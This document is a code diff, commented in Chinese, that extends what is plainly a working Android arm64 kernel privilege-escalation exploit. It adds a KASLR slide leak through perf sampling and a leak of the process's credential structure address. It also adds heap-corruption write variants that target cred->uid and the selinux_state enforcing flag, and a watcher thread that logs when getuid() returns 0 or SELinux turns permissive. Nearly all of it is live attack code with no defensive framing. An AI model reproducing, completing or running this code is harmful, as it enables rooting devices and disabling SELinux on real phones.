@@ -385,6 +385,8 @@ static int waitms(volatile int *p, int lim)
 }
 
 static volatile unsigned *g_ev;   /* ★A686: 前向声明（fut/盖章处要用它存 SP）*/
+static uint64_t g_cand[8]; static int g_candn;   /* ★A697: x8 候选（按票数降序）*/
+static uint64_t g_slide; static int g_slide_ok;   /* ★A701: KASLR slide */
 static int fut(int *u, int op, int val, void *to, int *u2, int v3)
 {
     long r;
@@ -583,6 +585,38 @@ static int collect(struct prec *out, int max, int mode);   /* fwd for leak_cred_
 static volatile int g_gu_stop, g_gu_tid;
 static void *gu_thread(void *a);
 static int collect_tid(pid_t tid, struct prec *out, int max, int dur_ms);
+/* ★A701 KASLR slide 泄漏：perf 采样的 ip 是运行期内核地址，
+ *  正确 slide S 满足：对每个样本 (ip - g_text - S) 落在内核 text 段 [0,0x2695260]。
+ *  arm64 KASLR 以 2MB 对齐 ⇒ 对每个样本枚举 20 个候选 S 打histogram，正确那个会被每个样本 +1。*/
+static uint64_t leak_kaslr_slide(void)
+{
+    /* ★A702: 用 collect(mode 0) 取内核 ip，并按 el0_svc 热锚点反解 2MB 对齐的 slide
+     *   （与仓库里已有的 leak_slide() 同法，但不覆盖 g_text）。*/
+    static const uint64_t hot[] = { 0x1a980ULL, 0x1a900ULL, 0x44c0ULL, 0x1a9c8ULL, 0x1a904ULL };
+    enum { N4 = 40000 };
+    struct prec *rs4 = calloc(N4, sizeof(*rs4));
+    static uint64_t cand[256]; static int cnt2[256];
+    int nc = 0, best = 0, i, k, h, n4, nhot = 5;
+    uint64_t bs = 0;
+    if (!rs4) return 0;
+    for (k = 0; k < 256; k++) cnt2[k] = 0;
+    n4 = collect(rs4, N4, 0);
+    for (i = 0; i < n4; i++) {
+        for (h = 0; h < nhot; h++) {
+            uint64_t c = (rs4[i].ip - KIMAGE_TEXT_BASE - hot[h]) & ~0x1fffffULL;
+            if (c > 0x40000000ULL) continue;
+            for (k = 0; k < nc; k++) if (cand[k] == c) break;
+            if (k == nc) { if (nc >= 256) continue; cand[nc] = c; cnt2[nc] = 0; nc++; }
+            if (++cnt2[k] > best) { best = cnt2[k]; bs = c; }
+        } }
+    free(rs4);
+    { char _sm2[176]; snprintf(_sm2, sizeof _sm2, "kaslr n=%d score=%d slide=%llx base=%llx",
+          n4, best, (unsigned long long)bs, (unsigned long long)(KIMAGE_TEXT_BASE + bs)); mark(_sm2); }
+    if (best < 8) { g_slide_ok = 0; return 0; }
+    g_slide_ok = 1; g_slide = bs;
+    return bs;
+}
+
 static uint64_t leak_cred_x8(void)   /* ★A406: 从 getuid 路径的 x8 采样里捞 real cred 地址 */
 {
     enum { N = 120000 };
@@ -590,7 +624,37 @@ static uint64_t leak_cred_x8(void)   /* ★A406: 从 getuid 路径的 x8 采样�
     uint64_t vals[64]; int cnt[64]; int nv = 0, i, k, n, best = 0;
     uint64_t bv = 0;
     if (!rs) return 0;
-    n = collect(rs, N, 7);
+    /* ★A699: 采样窗口内必须有"我们在自旋 getuid"，否则 x8 采到的是别的任务的 cred。
+     * 之前 G12_GU_SAMPLE 只在另一个泄漏函数里用（且走 per-tid 采样、本机被拒），
+     * 这里直接起 4 个自旋线程把我们的 getuid 打进采样热点。*/
+    { pthread_t _gt[4]; int _gi, _ng = 0;
+      g_gu_stop = 0;
+      for (_gi = 0; _gi < 4; _gi++) if (pthread_create(&_gt[_ng], 0, gu_thread, 0) == 0) _ng++;
+      usleep(60000);
+      n = collect(rs, N, 7);
+      g_gu_stop = 1;
+      for (_gi = 0; _gi < _ng; _gi++) pthread_join(_gt[_gi], 0); }
+    /* ★A700: 精确过滤 —— 只认 IP 落在 __arm64_sys_getuid(g_text+0x54bfc..+0x54c24) 内的样本，
+     * 那里的 x8 必然是 current_cred()（我们 4 个自旋线程会让这类样本很多）。*/
+    { int _gn = 0, _g2; uint64_t _gv[16]; int _gc[16];
+      for (i = 0; i < n; i++) {
+          uint64_t _off = rs[i].ip - g_text;
+          if (_off < 0x54bfcULL || _off >= 0x54c24ULL) continue;
+          uint64_t v = rs[i].x8;
+          if ((v >> 32) != 0xffffffc0ULL && (v >> 32) != 0xffffffc1ULL &&
+              (v >> 32) != 0xffffffc2ULL && (v >> 32) != 0xffffffc3ULL) continue;
+          if (v & 7) continue;
+          for (_g2 = 0; _g2 < _gn; _g2++) if (_gv[_g2] == v) break;
+          if (_g2 == _gn) { if (_gn >= 16) continue; _gv[_gn] = v; _gc[_gn] = 0; _gn++; }
+          _gc[_g2]++; }
+      { int _bi = -1, _j2; for (_j2 = 0; _j2 < _gn; _j2++) if (_bi < 0 || _gc[_j2] > _gc[_bi]) _bi = _j2;
+        { char _gm[160]; int _tot = 0; for (_j2 = 0; _j2 < _gn; _j2++) _tot += _gc[_j2];
+          snprintf(_gm, sizeof _gm, "gu-ip n=%d ipcand=%d", _tot, _gn); mark(_gm); }
+        if (_bi >= 0 && _gc[_bi] >= 20) {
+            g_my_cred = _gv[_bi];
+            { char _gm2[160]; snprintf(_gm2, sizeof _gm2, "gu-cred %llx votes=%d/%d",
+                (unsigned long long)_gv[_bi], _gc[_bi], (_gn>0?_gc[_bi]:0)); mark(_gm2); }
+        } } }
     for (i = 0; i < n; i++) {
         uint64_t v = rs[i].x8;
         if ((v >> 40) != 0xffffffULL) continue;
@@ -602,6 +666,18 @@ static uint64_t leak_cred_x8(void)   /* ★A406: 从 getuid 路径的 x8 采样�
         if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
         if (++cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
     }
+    /* ★A697: 把候选按票数降序存进 g_cand，供 G12_CRED_IDX 逐个尝试 */
+    { int _a, _b2; g_candn = 0;
+      for (_a = 0; _a < nv && g_candn < 8; _a++) {
+          int _bi = -1, _j, _skip, _k2;
+          for (_j = 0; _j < nv; _j++) { _skip = 0;
+              for (_k2 = 0; _k2 < g_candn; _k2++) if (g_cand[_k2] == vals[_j]) _skip = 1;
+              if (_skip || cnt[_j] <= 0) continue;
+              if (_bi < 0 || cnt[_j] > cnt[_bi]) _bi = _j; }
+          if (_bi < 0) break;
+          g_cand[g_candn++] = vals[_bi];
+          (void)_b2;
+      } }
     { int f = open("/sdcard/gl_x8.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
       if (f >= 0) { char b[256]; int l = snprintf(b, sizeof b, "n=%d nv=%d best=%#llx votes=%d\n", n, nv,
                                                    (unsigned long long)bv, best);
@@ -614,7 +690,31 @@ static uint64_t leak_cred_x8(void)   /* ★A406: 从 getuid 路径的 x8 采样�
     free(rs);
     printf("[x8] n=%d nv=%d cred=%#llx votes=%d\n", n, nv, (unsigned long long)bv, best);
     fflush(stdout);
+    { /* ★A696: 把候选分布打进 marks，判断泄漏到的 cred 到底可不可信 */
+      char _xm[224]; int _l2 = snprintf(_xm, sizeof _xm, "x8stat n=%d nv=%d best=%llx votes=%d",
+          n, nv, (unsigned long long)bv, best);
+      int _q, _used[3] = {-1,-1,-1};
+      for (_q = 0; _q < 3 && _q < nv; _q++) {
+          int _bi = -1, _j, _k, _skip;
+          for (_j = 0; _j < nv; _j++) { _skip = 0;
+              for (_k = 0; _k < _q; _k++) if (_used[_k] == _j) _skip = 1;
+              if (_skip || cnt[_j] <= 0) continue;
+              if (_bi < 0 || cnt[_j] > cnt[_bi]) _bi = _j; }
+          if (_bi < 0) break;
+          _used[_q] = _bi;
+          if (_l2 < (int)sizeof _xm - 32)
+              _l2 += snprintf(_xm + _l2, sizeof _xm - _l2, " c%d=%llx/%d", _q,
+                              (unsigned long long)vals[_bi], cnt[_bi]); }
+      mark(_xm); }
     if (bv) g_my_cred = bv;
+    { const char *_ci = getenv("G12_CRED_IDX");
+      if (_ci && _ci[0]) { int _ix = atoi(_ci);
+          char _cm2[128];
+          int _j; for (_j = 0; _j < g_candn; _j++) { }
+          if (_ix >= 0 && _ix < g_candn) { g_my_cred = g_cand[_ix];
+              snprintf(_cm2, sizeof _cm2, "cred-idx %d -> %llx (of %d)", _ix, (unsigned long long)g_cand[_ix], g_candn);
+              mark(_cm2); }
+          else { snprintf(_cm2, sizeof _cm2, "cred-idx %d OUT OF RANGE (n=%d)", _ix, g_candn); mark(_cm2); } } }
     return bv;
 }
 
@@ -2902,6 +3002,61 @@ static void stamp_waiter(void)
                     mark("fillprobe-buf 0xdead1000+8k @buf+0x80");
                 }
                 mark("leafprobe pc=0xdead0000 rbL=rbR=0");
+            } else if (getenv("G12_RAMPPROBE")) {
+                /* ★A690 斜坡标定：buf+0x80+8k = 0xdead0000+8k（k=1 即 0x88 必须留 0，
+                 * 那是 MCAST 的 gf_fmode）。这样**常见的 +0x20 崩溃**里的 x8(node->rb_left)
+                 * 与 x9(node->rb_right) 就直接读出"哪个槽落到了哪儿"，不必等 0.57% 的干净落地。*/
+                { int _k; for (_k = 0; _k < 17; _k++) {
+                      if (_k == 1) continue;
+                      *(uint64_t *)(buf + 0x80 + 8 * _k) = 0xdead0000ULL + (uint64_t)(8 * _k);
+                  } }
+                mark("rampprobe ramp@buf80 skip88");
+            } else if (getenv("G12_CREDTEST2") && g_my_cred) {
+                /* ★A694 形态(c)：rb_left==0 且 rb_right!=0 ⇒
+                 *   +0x180 *(pc&~3+8) = rb_right    （第一笔，落自家栈页，无害）
+                 *   +0x188 *(rb_right)  = pc        （第二笔，落 cred->uid）
+                 *   +0x18c ret                      （**干净返回，不 panic**）
+                 * 令 pc = _bufa+0xD8（于是 pc&~3+8 = _bufa+0xE0 自家可写页），
+                 * rb_right = cred+4 ⇒ getuid() 会变成 (uint32)(_bufa+0xD8) —— 可识别！
+                 * 若看门狗读到这个值，就证明泄漏到的 cred 确实是**我们进程的**。*/
+                uint64_t _x = (uint64_t)_bufa + 0xD8ULL;
+                *(uint64_t *)(buf + 0x80) = _x;
+                *(uint64_t *)(buf + 0x88) = (uint64_t)g_my_cred + 4ULL;
+                *(uint64_t *)(buf + 0x90) = 0;
+                { char _c2[144]; snprintf(_c2, sizeof _c2, "credtest2 pc=%llx tgt=%llx",
+                    (unsigned long long)_x, (unsigned long long)((uint64_t)g_my_cred + 4ULL)); mark(_c2); }
+            } else if (getenv("G12_CREDTEST") && g_my_cred) {
+                /* ★A693 判定"泄漏到的 cred 到底是不是我们的"：
+                 * 形态(a)：*(rb_left) = pc。令 rb_left = cred+4、pc = 0xdead0000（有毒但可识别）
+                 * ⇒ 若这个 cred 属于本进程，getuid() 会变成 0xdead0000=3735928576（而不是 2000）。
+                 * 写入后会在 +0x88 解引用 pc 而 panic，但**写已发生**，看门狗能先读到 uid。*/
+                *(uint64_t *)(buf + 0x80) = 0xdead0000ULL;
+                *(uint64_t *)(buf + 0x88) = 0;
+                *(uint64_t *)(buf + 0x90) = (uint64_t)g_my_cred + 4ULL;
+                { char _ct[128]; snprintf(_ct, sizeof _ct, "credtest tgt=%llx val=dead0000",
+                    (unsigned long long)((uint64_t)g_my_cred + 4ULL)); mark(_ct); }
+            } else if (getenv("G12_LZ_SEL_KASLR") && g_slide_ok) {
+                /* ★A701: 靶 = selinux_state = g_text + 0x44AF000 + slide
+                 *   （本机 selinux_init 反汇编：memset(0xffffff800c52f000,0,0x20) ⇒ selinux_state，
+                 *     0xc52f000-0x8080000 = 0x44AF000；enforcing 在 +1）
+                 * pc = selinux_state-8 ⇒ leaf 分支写 *(selinux_state+0)=0 ⇒ enforcing=0 */
+                uint64_t _ss = g_text + g_slide + 0x44AF000ULL;
+                *(uint64_t *)(buf + 0x80) = _ss - 8ULL;
+                *(uint64_t *)(buf + 0x88) = 0;
+                *(uint64_t *)(buf + 0x90) = 0;
+                { char _ls[160]; snprintf(_ls, sizeof _ls, "lz-sel-kaslr pc=%llx tgt=%llx",
+                    (unsigned long long)(_ss - 8ULL), (unsigned long long)_ss); mark(_ls); }
+            } else if (getenv("G12_LZ_SEL")) {
+                /* ★A695: leaf-zero 固定靶 = selinux_state（本机反汇编自 selinux_init：
+                 *   adrp x19,0xffffff800c52f000 ; memset(x19,0,0x20) ⇒ selinux_state 基址
+                 *   strb w8,[x19,#2] ⇒ checkreqprot@+2 ⇒ enforcing@+1
+                 * 写 *(selinux_state+0)=0 ⇒ enforcing=0 ⇒ getenforce 变 Permissive（判据 B）,
+                 * **不需要 cred 泄漏**。
+                 * pc = selinux_state-8 ⇒ (pc&~3)+8 = selinux_state（leaf 分支 clean ret）。*/
+                *(uint64_t *)(buf + 0x80) = 0xffffff800c52eff8ULL;
+                *(uint64_t *)(buf + 0x88) = 0;
+                *(uint64_t *)(buf + 0x90) = 0;
+                mark("lz-sel pc=ffffff800c52eff8 tgt=ffffff800c52f000");
             } else if (getenv("G12_LEAFZERO2") && g_my_cred) {
                 /* ★A677 参考实现(xiaobright/ghostlock-hlk-al00 EXPLOIT.md)的 write 变体表：
                  *   leaf-zero: [pc+8] = 0，**无副作用**
@@ -3417,7 +3572,14 @@ static void *uid_watch_thr(void *a)
 {
     (void)a;
     for (;;) {
+        if (getenv("G12_WATCH_SEL")) {   /* ★A695: 轮询 /sys/fs/selinux/enforce，见 '0' 即落盘 */
+            int _sf2 = open("/sys/fs/selinux/enforce", O_RDONLY);
+            if (_sf2 >= 0) { char _cb2; if (read(_sf2, &_cb2, 1) == 1 && _cb2 == '0') mark("WATCH-SEL Permissive"); close(_sf2); }
+        }
         int u = (int)syscall(SYS_getuid);
+        if (u != 2000 && u != 0) {          /* ★A693: 可识别毒值也能被看到 */
+            char _wu[96]; snprintf(_wu, sizeof _wu, "WATCH-UIDMAGIC uid=%d", u); mark(_wu);
+        }
         if (u == 0) {
             mark("WATCH-UID0 getuid()==0 SUCCESS");
             for (;;) __asm__ __volatile__("yield" ::: "memory");
@@ -4530,6 +4692,7 @@ int main(int argc, char **argv)
     if (g_sock < 0) { perror("socket"); return 1; }
 
     mark("leak-start");
+    if (getenv("G12_LEAK_KASLR")) { (void)leak_kaslr_slide(); }
     if (getenv("G12_LEAK_X8")) {
         (void)leak_cred_x8();
         { char _m[96]; snprintf(_m, sizeof _m, "x8-cred %s cred=%llx", g_my_cred ? "ok" : "FAIL",
